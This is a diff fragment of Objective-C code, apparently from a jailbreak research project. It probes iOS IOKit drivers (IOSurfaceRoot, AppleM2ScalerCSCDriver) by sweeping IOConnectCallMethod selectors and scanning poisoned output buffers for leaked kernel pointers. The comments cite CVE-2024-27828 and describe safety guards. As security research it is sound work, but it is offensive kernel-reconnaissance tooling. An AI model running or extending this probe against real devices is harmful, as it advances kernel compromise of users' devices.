+        // kIOMainPortDefault is documented as a synonym for NULL, so 0 is the portable
+        // spelling and the kIOMasterPortDefault/kIOMainPortDefault rename never enters this
+        // file.
+        const unsigned int q93_mainport = (unsigned int)0;
+        const unsigned int q93_selftask = mach_task_self();
+        __block unsigned int q93_conn_iosurf = 0;
+        __block unsigned int q93_conn_scaler = 0;
+        kern_return_t q93_open_kr_iosurf = KERN_FAILURE;
+        kern_return_t q93_open_kr_scaler = KERN_FAILURE;
+        NSString *q93_class_iosurf = @"<unknown>";
+        NSString *q93_class_scaler = @"<unknown>";
+
+        // One opener, used twice. The iterator drain releases BEFORE testing the bound: the
+        // obvious "while ((extra = next()) != 0 && drain < N)" takes a +1 reference on the
+        // object that trips the bound and then exits without releasing it -- a leaked mach
+        // port send right in the very loop whose job is release discipline (audit-1 e90-10).
+        unsigned int (^q93_open_target)(const char *, uint32_t, kern_return_t *, NSString **) =
+            ^unsigned int(const char *q93_cls, uint32_t q93_type, kern_return_t *q93_krout, NSString **q93_clsout) {
+            if (q93_krout) { *q93_krout = KERN_FAILURE; }
+            if (!q93_symbols_ok) { return 0; }
+            CFMutableDictionaryRef q93_dict = q93_f_match(q93_cls);
+            if (q93_dict == NULL) { return 0; }
+            unsigned int q93_iter = 0;
+            unsigned int q93_svc = 0;
+            // IOServiceGetMatchingServices consumes one reference on the dictionary.
+            kern_return_t q93_krm = q93_f_getsvcs(q93_mainport, q93_dict, &q93_iter);
+            if (q93_krm == KERN_SUCCESS && q93_iter != 0) {
+                q93_svc = q93_f_next(q93_iter);
+                if (q93_svc != 0 && q93_f_objclass != NULL && q93_clsout != NULL) {
+                    char q93_cname[128];
+                    memset(q93_cname, 0, sizeof(q93_cname));
+                    if (q93_f_objclass(q93_svc, q93_cname) == KERN_SUCCESS) {
+                        q93_cname[sizeof(q93_cname) - 1] = '\0';
+                        NSString *q93_cs = [NSString stringWithUTF8String:q93_cname];
+                        if (q93_cs != nil) { *q93_clsout = q93_cs; }
+                    }
+                }
+                unsigned int q93_extra = 0;
+                int q93_drain = 0;
+                while ((q93_extra = q93_f_next(q93_iter)) != 0) {
+                    q93_f_release(q93_extra);
+                    q93_drain++;
+                    if (q93_drain >= 1024) { break; }
+                }
+                q93_f_release(q93_iter);
+            } else if (q93_iter != 0) {
+                q93_f_release(q93_iter);
+            }
+            if (q93_svc == 0) { return 0; }
+            unsigned int q93_conn = 0;
+            kern_return_t q93_kro = q93_f_open(q93_svc, q93_selftask, q93_type, &q93_conn);
+            if (q93_krout) { *q93_krout = q93_kro; }
+            q93_f_release(q93_svc);
+            if (q93_kro != KERN_SUCCESS || q93_conn == 0) {
+                // A failing IOServiceOpen that still hands back a non-zero handle leaks that
+                // port unless it is closed here (audit-2 E90-05b).
+                if (q93_conn != 0) { q93_f_close(q93_conn); }
+                return 0;
+            }
+            return q93_conn;
+        };
+
+        if (!q93_halt && !isr_stopped()) {
+            q93_conn_iosurf = q93_open_target("IOSurfaceRoot", 0u, &q93_open_kr_iosurf, &q93_class_iosurf);
+            q93_always([NSString stringWithFormat:@"JB93: IOSurfaceRoot t0 conn=%u kr=0x%08X %@ clase=%@",
+                        q93_conn_iosurf, (unsigned int)q93_open_kr_iosurf,
+                        q93_decode((unsigned int)q93_open_kr_iosurf), q93_class_iosurf]);
+        }
+        if (!q93_halt && !isr_stopped()) {
+            // The scaler is the POSITIVE CONTROL OF THE IOKit CHANNEL (stage D). It is the one
+            // (connection, selector) pair in this project's history that ever returned
+            // KERN_SUCCESS (:79515, selector 11). It is a different dispatch table from
+            // IOSurfaceRoot's, which is why selector 11 is NOT excluded there even though it
+            // is hard-excluded on IOSurfaceRoot: THE EXCLUSION LISTS ARE PER TARGET.
+            q93_conn_scaler = q93_open_target("AppleM2ScalerCSCDriver", 0u, &q93_open_kr_scaler, &q93_class_scaler);
+            q93_always([NSString stringWithFormat:@"JB93: AppleM2ScalerCSCDriver t0 conn=%u kr=0x%08X %@ clase=%@",
+                        q93_conn_scaler, (unsigned int)q93_open_kr_scaler,
+                        q93_decode((unsigned int)q93_open_kr_scaler), q93_class_scaler]);
+        }
+        // Idempotent for the same reason q93_free_bufs is: the specification puts connection
+        // close in both Author 1's list and Author 4's foot.
+        void (^q93_close_conns)(void) = ^{
+            if (q93_f_close != NULL) {
+                if (q93_conn_iosurf != 0) { q93_f_close(q93_conn_iosurf); q93_conn_iosurf = 0; }
+                if (q93_conn_scaler != 0) { q93_f_close(q93_conn_scaler); q93_conn_scaler = 0; }
+            }
+        };
+
+        // =================================================================================
+        // q93_run_cell -- THE ONLY PLACE IN JB93 THAT CALLS IOConnectCallMethod.
+        // Authors 2 and 3 call it and reimplement nothing. No other site may invoke
+        // IOConnectCallMethod, re-poison a buffer, or touch an IN/OUT counter.
+        // Returns the cell record, NEVER nil, and appends it to q93_ledger.
+        // =================================================================================
+        NSMutableDictionary *(^q93_run_cell)(NSString *, unsigned int, uint32_t, uint32_t, size_t,
+                                             uint32_t, size_t, unsigned char) =
+            ^NSMutableDictionary *(NSString *q93_stage, unsigned int q93_conn, uint32_t q93_sel,
+                                   uint32_t q93_in_scalars, size_t q93_in_bytes,
+                                   uint32_t q93_out_scalar_cap, size_t q93_out_struct_cap,
+                                   unsigned char q93_poison) {
+            // ---- 5.1 canonical key, built BEFORE anything can fail, so even a skipped cell
+            // carries the key V4 joins on and a gap in the join is visible as ONLY_PREV
+            // instead of silently vanishing.
+            NSString *q93_base = [NSString stringWithFormat:@"S%u-i%u-b%zu-o%u-c%zu-p%02X",
+                                  (unsigned)q93_sel, (unsigned)q93_in_scalars, q93_in_bytes,
+                                  (unsigned)q93_out_scalar_cap, q93_out_struct_cap,
+                                  (unsigned int)q93_poison];
+            int q93_rep_ordinal = 0;
+            NSNumber *q93_prev_ord = (NSNumber *)q93_key_seen[q93_base];
+            if (q93_prev_ord != nil) { q93_rep_ordinal = [q93_prev_ord intValue] + 1; }
+            q93_key_seen[q93_base] = @(q93_rep_ordinal);
+            NSString *q93_key = [NSString stringWithFormat:@"%@-r%d", q93_base, q93_rep_ordinal];
+
+            NSString *q93_target = @"UNKNOWN";
+            if (q93_conn != 0 && q93_conn == q93_conn_iosurf)      { q93_target = @"IOSurfaceRoot"; }
+            else if (q93_conn != 0 && q93_conn == q93_conn_scaler) { q93_target = @"AppleM2ScalerCSCDriver"; }
+
+            NSMutableDictionary *q93_r = [NSMutableDictionary dictionary];
+            q93_r[@"stage"]  = (q93_stage != nil) ? q93_stage : @"?";
+            q93_r[@"key"]    = q93_key;
+            q93_r[@"target"] = q93_target;
+            q93_r[@"sel"]    = @((long long)q93_sel);
+            q93_r[@"inS"]    = @((int)q93_in_scalars);
+            q93_r[@"inB"]    = @((int)q93_in_bytes);
+            q93_r[@"outS"]   = @((int)q93_out_scalar_cap);
+            q93_r[@"outB"]   = @((int)q93_out_struct_cap);
+            q93_r[@"poison"] = @((int)q93_poison);
+            // ADDED KEY, AND THE REASON IT IS NOT OPTIONAL. `called` is 1 only when
+            // IOConnectCallMethod actually ran. A skipped record carries kr_raw = -1, and -1
+            // is != 0xE00002C2, so a foot that derived "accepted" from the return code alone
+            // would count every SKIPPED cell of a halted run as an ACCEPTED cell and flip the
+            // admissibility ladder from CHANNEL_MUTE_NOT_EVALUATED (honest) to
+            // CHANNEL_OPEN_* (a claim nothing measured). The derivation the foot MUST use is:
+            //   called == 1 && sel <= 255 && kr_raw != (long long)0xE00002C2
+            q93_r[@"called"]   = @0;
+            q93_r[@"kr"]       = @"SKIPPED";
+            q93_r[@"kr_name"]  = @"SKIPPED_HALT";
+            q93_r[@"kr_raw"]   = @((long long)-1);
+            q93_r[@"retS"]     = @(-1);
+            q93_r[@"retB"]     = @(-1);
+            q93_r[@"diffB"]    = @0;
+            q93_r[@"diffS"]    = @0;
+            q93_r[@"beyondB"]  = @0;
+            q93_r[@"band1"]    = @0;
+            q93_r[@"band2"]    = @0;
+            q93_r[@"cand5"]    = @0;
+            q93_r[@"candPAC"]  = @0;
+            q93_r[@"ent"]      = @(0.0);
+            q93_r[@"hash"]     = @"";
+            q93_r[@"hex"]      = @"";
+            q93_r[@"canary"]   = @0;
+            q93_r[@"tailB"]    = @0;    // INTEGRACION: bytes acreditados y NUNCA clasificados
+
+            // ---- 1..4 the four refusals, in this order and not reordered -----------------
+            if (isr_stopped()) {
+                q93_aborted_by_stop = 1; q93_halt = YES;
+                q93_r[@"kr_name"] = @"SKIPPED_HALT";
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                return q93_r;
+            }
+            if (q93_halt) {
+                q93_r[@"kr_name"] = @"SKIPPED_HALT";
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                return q93_r;
+            }
+            if (q93_elapsed_ms() >= q93_budget_ms) {
+                q93_budget_exhausted = 1; q93_halt = YES;
+                q93_r[@"kr_name"] = @"SKIPPED_HALT";
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                return q93_r;
+            }
+            if (q93_calls_made >= Q93_MAX_CALLS) {
+                q93_halt = YES;
+                q93_r[@"kr_name"] = @"SKIPPED_CAP";
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                return q93_r;
+            }
+            NSString *q93_ikey = [NSString stringWithFormat:@"%@:%u", q93_target, (unsigned)q93_sel];
+            NSNumber *q93_ic = (NSNumber *)q93_invoke_count[q93_ikey];
+            if (q93_ic != nil && [q93_ic intValue] >= Q93_INVOKE_MAX) {
+                // CVE-2024-27828: s_create_shared_event leaks one retain per call. If a
+                // selector in this sweep turns out to be a creator AND its arity happens to
+                // match, JB93 takes at most 32 references and then stops calling it. This
+                // guard only ever trips on a selector that has already returned KERN_SUCCESS
+                // 32 times, which on IOSurfaceRoot is not the expected run at all.
+                q93_r[@"kr_name"] = @"SKIPPED_INVOKE_GUARD";
+                if (![q93_invoke_capped containsObject:q93_ikey]) { [q93_invoke_capped addObject:q93_ikey]; }
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                return q93_r;
+            }
+            if (!q93_symbols_ok || q93_f_call == NULL || !q93_bufs_ok ||
+                q93_out_struct == NULL || q93_out_scalars == NULL ||
+                q93_in_struct_buf == NULL || q93_in_scalars_buf == NULL || q93_exam == NULL) {
+                q93_r[@"kr_name"] = @"SKIPPED_NO_SYMBOL";
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                return q93_r;
+            }
+            if (q93_conn == 0) {
+                q93_r[@"kr_name"] = @"SKIPPED_NO_CONN";
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                return q93_r;
+            }
+            // DEFENSIVE BOUND, NOT AN INFERENCE GATE, and labelled as such so nobody reads a
+            // zero here as a finding. With the published grid (C <= 4, D <= 4096, inS <= 4,
+            // inB <= 32) this never fires; it exists because Author 2 or Author 3 can widen
+            // the grid in a later edit, and a declared capacity larger than the allocation is
+            // userspace heap corruption, which is strictly worse than a missing measurement.
+            if (q93_out_struct_cap > (size_t)Q93_OUT_STRUCT_CAP ||
+                q93_out_scalar_cap > (uint32_t)Q93_OUT_SCALAR_CAP ||
+                q93_in_bytes       > (size_t)Q93_IN_STRUCT_CAP ||
+                q93_in_scalars     > (uint32_t)Q93_IN_SCALAR_CAP) {
+                q93_r[@"kr_name"] = @"SKIPPED_CAPACITY_VIOLATION";
+                [q93_ledger addObject:q93_r]; q93_skipped_cells++;
+                // INTEGRACION: ademas de abortar la celda, PARA la corrida. Sin esto, una
+                // rejilla mal editada dispara esta rama en las 1536 celdas de la Etapa A y
+                // cada una llama a q93_always, que no tiene tope y hace fsync: 1536 fsyncs
+                // seguidos son la muerte por watchdog que este vector existe para evitar.
+                q93_halt = YES;
+                q93_always([NSString stringWithFormat:
+                            @"JB93: ABORTADA la celda %@: capacidad pedida fuera de la asignacion (outB=%zu max=%u, outS=%u max=%u, inB=%zu max=%u, inS=%u max=%u).",
+                            q93_key, q93_out_struct_cap, (unsigned)Q93_OUT_STRUCT_CAP,
+                            (unsigned)q93_out_scalar_cap, (unsigned)Q93_OUT_SCALAR_CAP,
+                            q93_in_bytes, (unsigned)Q93_IN_STRUCT_CAP,
+                            (unsigned)q93_in_scalars, (unsigned)Q93_IN_SCALAR_CAP]);
+                return q93_r;
+            }
+
+            // ---- 6 forensic cursor, PRE, fsync'd, BEFORE the trap -------------------------
+            // Granularity is per stage (section 6.2): ~4200 fsyncs would be the watchdog kill
+            // this log exists to survive, so only the cheap stages get a line per call. V2A
+            // and V2B write their own per-row and per-shape lines; this condition is FALSE for
+            // them, which is the whole point of having it.
+            BOOL q93_per_call_cursor = ([q93_stage isEqualToString:@"V1"] ||
+                                        [q93_stage isEqualToString:@"V2D"] ||
+                                        [q93_stage isEqualToString:@"V3"]);
+            if (q93_per_call_cursor) {
+                q93_cursor([NSString stringWithFormat:@"PRE %@ %@ %@", q93_stage, q93_target, q93_key]);
+            }
+
+            // ---- 7 INPUT BUFFERS TO ZERO, NEVER TO THE POISON -----------------------------
+            // 0xAA repeated eight times is 0xAAAAAAAAAAAAAAAA, a value a driver can read as an
+            // almost-canonical address. Zero is the least surprising value a scalar argument
+            // can carry, and the statement permits either. Nothing here is built to corrupt.
+            memset(q93_in_scalars_buf, 0, Q93_IN_SCALAR_CAP * sizeof(uint64_t));
+            memset(q93_in_struct_buf,  0, Q93_IN_STRUCT_CAP);
+
+            // ---- 8 repaint the OUTPUT buffers with the poison, entirely, every call -------
+            memset(q93_out_struct,  q93_poison, Q93_OUT_STRUCT_CAP);
+            memset(q93_out_scalars, q93_poison, Q93_OUT_SCALAR_CAP * sizeof(uint64_t));
+
+            // ---- 9 canaries ---------------------------------------------------------------
+            memset(q93_out_struct + Q93_OUT_STRUCT_CAP, 0xC3, Q93_CANARY);
+            for (uint32_t q93_ci = 0; q93_ci < Q93_CANARY_SLOTS; q93_ci++) {
+                q93_out_scalars[Q93_OUT_SCALAR_CAP + q93_ci] = 0xC3C3C3C3C3C3C3C3ULL;
+            }
+
+            // ---- 10 THE IN/OUT COUNTERS. THIS IS WHERE VECTOR E DIED. ---------------------
+            // Both are IN/OUT. Both are set to THIS CELL'S REQUESTED CAPACITY immediately
+            // before the call -- not to zero, and not left holding whatever the previous call
+            // wrote into them. A literal has no address, so both live in named lvalues.
+            uint32_t q93_out_cnt        = q93_out_scalar_cap;
+            size_t   q93_out_struct_cnt = q93_out_struct_cap;
+
+            // ---- 11 the call --------------------------------------------------------------
+            kern_return_t q93_kr = q93_f_call(q93_conn, q93_sel,
+                                              (q93_in_scalars > 0) ? q93_in_scalars_buf : NULL, q93_in_scalars,
+                                              (q93_in_bytes   > 0) ? q93_in_struct_buf  : NULL, q93_in_bytes,
+                                              q93_out_scalars, &q93_out_cnt,
+                                              q93_out_struct,  &q93_out_struct_cnt);
+            // ---- 12 counted AT THE CALL SITE ---------------------------------------------
+            q93_calls_made++;
+            q93_r[@"called"]  = @1;
+            q93_r[@"kr"]      = [NSString stringWithFormat:@"0x%08X", (unsigned int)q93_kr];
+            q93_r[@"kr_name"] = q93_decode((unsigned int)q93_kr);
+            q93_r[@"kr_raw"]  = @((long long)(unsigned int)q93_kr);
+            // retS and retB are the RAW values the kernel left in the IN/OUT counters. They
+            // are recorded, never used to clamp the examined region: see step 14.
+            // INTEGRACION: long long, no int. outputStructCnt es size_t; un driver que
+            // devolviera mas de 2^31 ahi truncaria a un entero negativo y el registro diria
+            // una mentira comprobable. No se usa para recortar nada, pero se registra bien.
+            q93_r[@"retS"]    = @((long long)q93_out_cnt);
+            q93_r[@"retB"]    = @((long long)q93_out_struct_cnt);
+            if (q93_per_call_cursor) {
+                q93_cursor([NSString stringWithFormat:@"POST %@ kr=0x%08X", q93_key, (unsigned int)q93_kr]);
+            }
+            if (q93_kr == KERN_SUCCESS) {
+                int q93_n = (q93_ic != nil) ? [q93_ic intValue] : 0;
+                q93_invoke_count[q93_ikey] = @(q93_n + 1);
+            }
+            // The one counter the admissibility gate ultimately rests on, and it can only be
+            // moved by a kern_return_t from a real call on an in-range selector. No byte JB93
+            // writes anywhere can raise it. The out-of-range control cells (0xFFFFFF) are
+            // excluded by the sel <= 255 test, by construction and not by a later filter.
+            if (q93_sel <= 255u && q93_kr != (kern_return_t)0xE00002C2) {
+                q93_accepted_cells++;
+                if (q93_out_struct_cap > 0 || q93_out_scalar_cap > 0) { q93_accepted_capacity++; }
+            }
+
+            // ---- 13 canary ----------------------------------------------------------------
+            int q93_canary_hit = 0;
+            for (uint32_t q93_ci = 0; q93_ci < Q93_CANARY; q93_ci++) {
+                if (q93_out_struct[Q93_OUT_STRUCT_CAP + q93_ci] != 0xC3) { q93_canary_hit = 1; break; }
+            }
+            if (!q93_canary_hit) {
+                for (uint32_t q93_ci = 0; q93_ci < Q93_CANARY_SLOTS; q93_ci++) {
+                    if (q93_out_scalars[Q93_OUT_SCALAR_CAP + q93_ci] != 0xC3C3C3C3C3C3C3C3ULL) { q93_canary_hit = 1; break; }
+                }
+            }
+            if (q93_canary_hit) {
+                q93_r[@"canary"] = @1;
+                q93_canary_broken = 1;
+                q93_halt = YES;
+                // Both things at once: a real finding (the kernel wrote past what it declared)
+                // and the signal that no number produced after it can be trusted. The run
+                // stops here.
+                q93_always([NSString stringWithFormat:@"JB93: *** CANARIO ROTO en %@ (%@ sel=%u outB=%zu outS=%u) ***",
+                            q93_key, q93_target, (unsigned)q93_sel, q93_out_struct_cap, (unsigned)q93_out_scalar_cap]);
+                q93_always(@"JB93: *** El kernel escribio mas alla de la capacidad declarada. CORRIDA DETENIDA. ***");
+                q93_always(@"JB93: *** Ningun numero posterior de esta corrida vale. Veredicto HARNESS_BROKEN. ***");
+                q93_cursor([NSString stringWithFormat:@"CANARY %@", q93_key]);
+            }
+
+            // ---- 14 difference over the DECLARED capacity ---------------------------------
+            // THE EXAMINED REGION IS [0, DECLARED CAPACITY), NOT [0, retB). A driver that
+            // leaks can write more than it admits having written, and clamping the examination
+            // to the kernel's own self-report would let it hide the leak by under-reporting.
+            // retB/retS are recorded raw, above, and clamp nothing.
+            int q93_diffB = q93_diff_count(q93_out_struct, q93_out_struct_cap, q93_poison);
+            int q93_diffS = q93_diff_slots(q93_out_scalars, q93_out_scalar_cap, q93_poison);
+            // ADDED MEASUREMENT, AND THE REASON IT EXISTS. beyondB counts differences in the
+            // part of the allocation the kernel was NEVER given permission to touch:
+            // [declared cap, Q93_OUT_STRUCT_CAP) of the struct buffer plus the unrequested
+            // scalar slots, in bytes. Without it, a cell with capacity (0,0) examines ZERO
+            // bytes, so its diff is zero for every possible run and the negative control NC2
+            // would be a DEAD GATE -- unable to catch the stale-poison and
+            // reset-the-counter-after-the-call bugs it was written to catch. With it, NC2 is
+            // live: a run where the poison is not repainted, or where a driver ignores the
+            // declared capacity, makes beyondB non-zero.
+            long q93_beyond = (long)q93_diff_count(q93_out_struct + q93_out_struct_cap,
+                                                   (size_t)Q93_OUT_STRUCT_CAP - q93_out_struct_cap,
+                                                   q93_poison);
+            q93_beyond += 8L * (long)q93_diff_slots(q93_out_scalars + q93_out_scalar_cap,
+                                                    (uint32_t)Q93_OUT_SCALAR_CAP - q93_out_scalar_cap,
+                                                    q93_poison);
+            q93_r[@"diffB"]   = @(q93_diffB);
+            q93_r[@"diffS"]   = @(q93_diffS);
+            q93_r[@"beyondB"] = @((int)q93_beyond);
+
+            // ---- 15 bands and candidates, one span at a time ------------------------------
+            int q93_b1 = 0, q93_b2 = 0, q93_c5 = 0, q93_cp = 0;
+            long q93_tail = 0L;
+            q93_scan_bands(q93_out_struct, q93_out_struct_cap, &q93_b1, &q93_b2, &q93_c5, &q93_cp, &q93_tail);
+            for (uint32_t q93_si = 0; q93_si < q93_out_scalar_cap; q93_si++) {
+                uint64_t q93_w = q93_out_scalars[q93_si];
+                int q93_cl = q93_classify(q93_w);
+                if (q93_cl == 1) { q93_b1++; }
+                else if (q93_cl == 2) { q93_b2++; }
+                else if (q93_cl == 5) { q93_c5++; }
+                else if (q93_cl == 0 && q93_pac_band(q93_w) != 0) { q93_cp++; }
+            }
+            q93_r[@"tailB"]   = @((int)q93_tail);
+            q93_r[@"band1"]   = @(q93_b1);
+            q93_r[@"band2"]   = @(q93_b2);
+            q93_r[@"cand5"]   = @(q93_c5);
+            q93_r[@"candPAC"] = @(q93_cp);
+
+            // ---- 16..18 staged examined region: entropy, hash, hex ------------------------
+            size_t q93_exam_len = q93_out_struct_cap + (size_t)q93_out_scalar_cap * sizeof(uint64_t);
+            if (q93_out_struct_cap > 0) { memcpy(q93_exam, q93_out_struct, q93_out_struct_cap); }
+            if (q93_out_scalar_cap > 0) {
+                memcpy(q93_exam + q93_out_struct_cap, q93_out_scalars,
+                       (size_t)q93_out_scalar_cap * sizeof(uint64_t));
+            }
+            double q93_e = shannon_entropy((const uint8_t *)q93_exam, q93_exam_len);
+            // MANDATORY GUARD. +dataWithJSONObject: RAISES for a NaN or an infinite double; it
+            // does not return nil. One bad leaf would cost the whole checkpoint file, which is
+            // exactly the on-disk record a panic would leave us with.
+            if (!(q93_e >= 0.0 && q93_e <= 8.0)) { q93_e = 0.0; }
+            q93_r[@"ent"]  = @(q93_e);
+            q93_r[@"hash"] = q93_fnv1a(q93_exam, q93_exam_len);
+            q93_r[@"hex"]  = q93_hex(q93_exam, q93_exam_len);
+
+            // ---- 19 ledger ----------------------------------------------------------------
+            [q93_ledger addObject:q93_r];
+            return q93_r;
+        };
+
+        // ---- identidad de la corrida: arranque, huella de rejilla --------------------------
+        // kern.boottime is CTLTYPE_STRUCT "S,timeval". For a 64-bit proc sysctl_boottime()
+        // emits struct user64_timeval {int64 tv_sec; int32 tv_usec;} = 16 bytes, byte-identical
+        // to the arm64 userspace struct timeval. oldlen is IN/OUT and is re-initialised before
+        // the call. Together with the pid it is how V4 tells "a second process" from "the same
+        // process pressed twice".
+        __block long long q93_boottime_sec = -1LL;
+        {
+            struct timeval q93_btv;
+            memset(&q93_btv, 0, sizeof(q93_btv));
+            size_t q93_btlen = sizeof(q93_btv);
+            errno = 0;
+            int q93_bt_rc = sysctlbyname("kern.boottime", &q93_btv, &q93_btlen, NULL, 0);
+            int q93_bt_e = errno;   // captured at once: any later call would clobber it
+            if (q93_bt_rc == 0 && q93_btlen >= sizeof(q93_btv)) {
+                q93_boottime_sec = (long long)q93_btv.tv_sec;
+            } else {
+                q93_always([NSString stringWithFormat:@"JB93: kern.boottime NO LEIDO (rc=%d errno=%d oldlen=%lu). boottime=-1.",
+                            q93_bt_rc, q93_bt_e, (unsigned long)q93_btlen]);
+            }
+        }
+
+        // LA HUELLA DE REJILLA, Y POR QUE YA NO SE VERIFICA.
+        // El Autor 1 entrego un bloque q93_fp_check para que el Autor 2 comparase SUS arrays
+        // contra estos literales, y el Autor 2 nunca lo llamo: q93_grid_verified se quedaba en
+        // -1 en toda corrida posible, q93_fp_check quedaba sin usar y la regla que el Autor 1
+        // escribio para el Autor 4 ("grid_verified == 0 implica cuarentena") no podia dispararse
+        // jamas. En la integracion se ha quitado la duplicacion en vez de la comprobacion: las
+        // Regiones 3 y 4 ya NO declaran sus propias copias de la rejilla, sino alias de estos
+        // mismos arrays (const uint32_t *const m93_A = q93_fp_a, etc.). Con un unico juego de
+        // literales la divergencia es imposible POR CONSTRUCCION, que es mas fuerte que una
+        // comprobacion, y no queda ninguna compuerta muerta publicada como si midiera algo.
+        NSString *q93_fp_src = [NSString stringWithFormat:
+            @"JB93|s1|A%u,%u,%u,%u|B%zu,%zu,%zu,%zu|C%u,%u,%u,%u|D%zu,%zu,%zu,%zu|P%u,%u,%u,%u,%u|O%u|X%u,%u,%u,%u|Q%u,%u,%u,%u,%u,%u|V3n%d|CAP%zu,%u",
+            (unsigned)q93_fp_a[0], (unsigned)q93_fp_a[1], (unsigned)q93_fp_a[2], (unsigned)q93_fp_a[3],
+            q93_fp_b[0], q93_fp_b[1], q93_fp_b[2], q93_fp_b[3],
+            (unsigned)q93_fp_c[0], (unsigned)q93_fp_c[1], (unsigned)q93_fp_c[2], (unsigned)q93_fp_c[3],
+            q93_fp_d[0], q93_fp_d[1], q93_fp_d[2], q93_fp_d[3],
+            (unsigned)q93_fp_p[0], (unsigned)q93_fp_p[1], (unsigned)q93_fp_p[2], (unsigned)q93_fp_p[3], (unsigned)q93_fp_p[4],
+            (unsigned)q93_fp_oor,
+            (unsigned)q93_fp_x[0], (unsigned)q93_fp_x[1], (unsigned)q93_fp_x[2], (unsigned)q93_fp_x[3],
+            (unsigned)q93_fp_q[0], (unsigned)q93_fp_q[1], (unsigned)q93_fp_q[2],
+            (unsigned)q93_fp_q[3], (unsigned)q93_fp_q[4], (unsigned)q93_fp_q[5],
+            q93_fp_reps,
+            (size_t)Q93_OUT_STRUCT_CAP, (unsigned)Q93_OUT_SCALAR_CAP];
+        const char *q93_fp_utf8 = [q93_fp_src UTF8String];
+        NSString *q93_grid_fingerprint = (q93_fp_utf8 != NULL)
+            ? q93_fnv1a((const unsigned char *)q93_fp_utf8, strlen(q93_fp_utf8))
+            : @"0000000000000000";
+        // ---- publicacion run-wide, repetible ---------------------------------------------
+        // Live counters have no final value until the foot. Publishing them here as well
+        // means that a stop, a panic or a jetsam between regions still leaves an honest set of
+        // numbers in the checkpoint instead of nothing. The block is idempotent; Author 4
+        // calls it again in region 6 and the later call simply overwrites with the final
+        // figures. The keys it owns are exactly the vec93_* ones NOT marked A4 in section 7.1.
+        void (^q93_publish_runwide)(void) = ^{
+            results[@"vec93_schema"]            = @1;
+            results[@"vec93_grid_fingerprint"]  = q93_grid_fingerprint;
+            results[@"vec93_pid"]               = @((int)getpid());
+            results[@"vec93_boottime_sec"]      = @(q93_boottime_sec);
+            results[@"vec93_calls_made"]        = @(q93_calls_made);
+            results[@"vec93_accepted_cells"]    = @(q93_accepted_cells);
+            results[@"vec93_accepted_capacity"] = @(q93_accepted_capacity);
+            results[@"vec93_cells_skipped"]     = @(q93_skipped_cells);
+            results[@"vec93_budget_ms"]         = @((int)Q93_BUDGET_MS);
+            results[@"vec93_elapsed_ms"]        = @((int)q93_elapsed_ms());
+            results[@"vec93_budget_exhausted"]  = @(q93_budget_exhausted);
+            results[@"vec93_aborted_by_stop"]   = @(q93_aborted_by_stop);
+            results[@"vec93_canary_broken"]     = @(q93_canary_broken);
+            results[@"vec93_symbols_ok"]        = @(q93_symbols_ok ? 1 : 0);
+            results[@"vec93_conn_opened"]       = @((q93_conn_iosurf != 0) ? 1 : 0);
+            results[@"vec93_open_kr"]           = [NSString stringWithFormat:@"0x%08X", (unsigned int)q93_open_kr_iosurf];
+            results[@"vec93_scaler_conn_opened"] = @((q93_conn_scaler != 0) ? 1 : 0);
+            results[@"vec93_scaler_open_kr"]    = [NSString stringWithFormat:@"0x%08X", (unsigned int)q93_open_kr_scaler];
+            results[@"vec93_ledger_cells"]      = @((int)[q93_ledger count]);
+            results[@"vec93_log_lines_suppressed"] = @(q93_suppressed);
+            results[@"vec93_invoke_capped"]     = q93_invoke_capped;
+        };
+        q93_publish_runwide();
+        q93_always([NSString stringWithFormat:@"JB93: huella de rejilla=%@ pid=%d boottime=%lld",
+                    q93_grid_fingerprint, (int)getpid(), q93_boottime_sec]);
+
+        // =================================================================================
+        // ===== JB93 REGION 2: V1 CALIBRACION Y CONTROLES (AUTOR 1) =====
+        // =================================================================================
+        //
+        // WHAT V1 CERTIFIES, AND WHAT IT DOES NOT. V1 certifies the DETECTOR. Its positive
+        // control is sysctlbyname(), which is NOT IOKit. If V1 passes and V2 sees no byte at
+        // all, the only thing established is that the detector works and the IOKit channel was
+        // silent. V1 says nothing whatsoever about whether an IOConnectCallMethod writes.
+        __block int  k93_published           = 0;
+        __block int  k93_selftest_planted    = 16;
+        __block int  k93_selftest_detected   = -1;   // against poison A; -1 = not run
+        __block int  k93_selftest_detected_b = -1;   // against poison B; -1 = not run
+        __block int  k93_sysctl_ostype_rc    = -1;
+        __block int  k93_sysctl_ostype_bytes = -1;
+        __block int  k93_sysctl_osrelease_rc = -1;
+        __block int  k93_sysctl_osrelease_bytes = -1;
+        __block int  k93_sysctl_bytes        = 0;    // sum, feeds the foot's self-test book
+        __block int  k93_detector_certified  = 0;
+        // INTEGRACION: el control negativo es TRIESTADO, no booleano.
+        //   -1 NO EVALUADO (no llegaron a correr las tres llamadas)
+        //    0 SUCIO       (una de las tres movio bytes en su region declarada)
+        //    1 LIMPIO      (las tres corrieron y ninguna movio nada)
+        // Con un booleano, una parada en el primer segundo dejaba k93_neg_clean en 0 y el
+        // pie publicaba BYTES93_HARNESS_BROKEN por no haber medido: convertia "no se midio"
+        // en "el arnes esta roto", que es una afirmacion distinta y falsa.
+        __block int  k93_neg_state           = -1;
+        __block int  k93_nc_called           = 0;    // cuantos de los tres controles corrieron
+        __block long k93_nc_overrun          = 0L;   // bytes movidos FUERA de la capacidad declarada
+        __block int  k93_poison_band         = -1;   // -1 = not run; 0 = poison is class 0, as it must be
+        __block int  k93_nc1_diff            = -1;
+        __block int  k93_nc2_diff            = -1;
+        __block int  k93_nc3_diff            = -1;
+        __block NSString *k93_nc1_kr = @"NOT_RUN";
+        __block NSString *k93_nc2_kr = @"NOT_RUN";
+        __block NSString *k93_nc3_kr = @"NOT_RUN";
+        __block NSString *k93_ostype    = @"UNKNOWN";
+        __block NSString *k93_osrelease = @"UNKNOWN";
+        __block NSString *k93_verdict   = @"V1_NOT_EVALUATED";
+        BOOL k93_go = (!q93_halt && q93_bufs_ok && !isr_stopped());
+
+        q93_always(@"JB93: --- V1 CALIBRACION: certifica el DETECTOR, no el canal IOKit ---");
+
+        // ---- V1.1 PURO: cero llamadas al sistema -----------------------------------------
+        // Poison the whole output-struct buffer, plant 16 known bytes at offset 64, and count
+        // the differences with THE SAME counter the rest of the vector uses. If this does not
